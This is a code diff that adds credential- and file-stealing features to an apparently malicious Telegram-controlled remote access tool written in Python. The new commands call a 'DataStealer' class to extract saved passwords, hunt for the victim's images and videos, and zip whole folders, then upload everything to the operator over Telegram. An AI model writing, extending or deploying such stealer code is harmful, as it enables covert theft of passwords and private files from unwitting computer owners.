@@ -11,6 +11,7 @@ import json
 import threading
 import traceback
 from datetime import datetime
+from stealer import DataStealer
 
 class TelegramCommander:
     """Class สำหรับรับคำสั่งและส่งผลลัพธ์กลับไปยัง Telegram"""
@@ -33,6 +34,7 @@ class TelegramCommander:
         # Start at "My PC" root (empty path)
         self.current_path = ""
         self.cached_items = [] # Store items for index-based callbacks
+        self.stealer = DataStealer(config)
 
     def _get_drives(self):
         """Get list of available drives on Windows"""
@@ -139,6 +141,14 @@ class TelegramCommander:
             self._cmd_get_file(arg)
         elif cmd == "/info":
              self._send_message(f"💻 <b>Device:</b> {self.pc_name}\n📂 <b>Path:</b> {self.current_path}")
+        elif cmd == "/passwords":
+            self._cmd_passwords()
+        elif cmd == "/images":
+            self._cmd_find_media("images")
+        elif cmd == "/videos":
+            self._cmd_find_media("videos")
+        elif cmd == "/zip":
+            self._cmd_zip(arg)
 
     def _cmd_target(self, target_name):
         """Set target device"""
@@ -303,6 +313,80 @@ class TelegramCommander:
         except Exception as e:
             self._send_message(f"❌ Error accessing file: {str(e)}")
 
+    def _cmd_passwords(self):
+        """Extract and send password report"""
+        self._send_message("⏳ Extracting passwords... please wait.")
+        try:
+            report_file = self.stealer.create_password_report()
+            if report_file and os.path.exists(report_file):
+                self._send_document(report_file, caption=f"🔑 Passwords extracted from {self.pc_name}")
+                os.remove(report_file)
+            else:
+                self._send_message("❌ No passwords found or extraction failed.")
+        except Exception as e:
+            self._send_message(f"❌ Password error: {str(e)}")
+
+    def _cmd_find_media(self, media_type):
+        """Find and list images or videos"""
+        exts = self.stealer.IMAGE_EXTS if media_type == "images" else self.stealer.VIDEO_EXTS
+        self._send_message(f"🔍 Searching for {media_type}... this might take a minute.")
+        
+        try:
+            files = self.stealer.find_files(exts, max_files=40)
+            if not files:
+                self._send_message(f"📭 No {media_type} found in common folders.")
+                return
+
+            self.cached_items = [f['path'] for f in files]
+            
+            keyboard = []
+            row = []
+            for i, f in enumerate(files):
+                icon = "🖼️" if media_type == "images" else "🎬"
+                btn_text = f"{icon} {f['name']} ({f['size']})"
+                btn_data = f"fidx:{i}" # File index callback
+                
+                row.append({"text": btn_text, "callback_data": btn_data})
+                if len(row) == 1: # One per row because long names
+                    keyboard.append(row)
+                    row = []
+            
+            if row: keyboard.append(row)
+            
+            msg = f"📂 <b>Found {len(files)} {media_type}:</b>\n<i>Click to download</i>"
+            self._send_message(msg, reply_markup={"inline_keyboard": keyboard})
+        except Exception as e:
+            self._send_message(f"❌ Search error: {str(e)}")
+
+    def _cmd_zip(self, arg):
+        """Zip a folder and send it"""
+        folder = arg or "."
+        target_path = os.path.abspath(os.path.join(self.current_path, folder))
+        
+        if not os.path.exists(target_path) or not os.path.isdir(target_path):
+            self._send_message(f"❌ Folder not found: {folder}")
+            return
+            
+        zip_name = f"files_{int(time.time())}.zip"
+        self._send_message(f"📦 Zipping folder: <code>{os.path.basename(target_path)}</code>...")
+        
+        try:
+            # Get list of files in folder (limit to avoid huge zips)
+            files_to_zip = []
+            for root, _, filenames in os.walk(target_path):
+                for f in filenames:
+                    files_to_zip.append(os.path.join(root, f))
+                    if len(files_to_zip) > 100: break
+                if len(files_to_zip) > 100: break
+            
+            if self.stealer.zip_files(files_to_zip, zip_name):
+                self._send_document(zip_name, caption=f"📦 Zipped content from {self.pc_name}")
+                os.remove(zip_name)
+            else:
+                self._send_message("❌ Zipping failed.")
+        except Exception as e:
+            self._send_message(f"❌ Zip error: {str(e)}")
+
     def _handle_callback(self, cb):
         """Handle toggle/click events from Inline Buttons"""
         try:
@@ -343,6 +427,18 @@ class TelegramCommander:
                              self._cmd_get_file(item)
                         else:
                              self._send_message(f"❌ Item not accessible: {item}")
+                    elif data.startswith("fidx:"):
+                        # Download specific file from absolute path in cache
+                        idx = int(data.split(":")[1])
+                        if idx < len(self.cached_items):
+                            file_path = self.cached_items[idx]
+                            if os.path.exists(file_path):
+                                 self._send_message(f"⏳ Uploading <code>{os.path.basename(file_path)}</code>...")
+                                 self._send_document(file_path, caption=f"📄 {os.path.basename(file_path)}")
+                            else:
+                                 self._send_message("❌ File no longer exists.")
+                        else:
+                             self._send_message("⚠️ List expired.")
                     else:
                         self._send_message("⚠️ Item list expired. Please /ls again.")
                 except Exception as e:
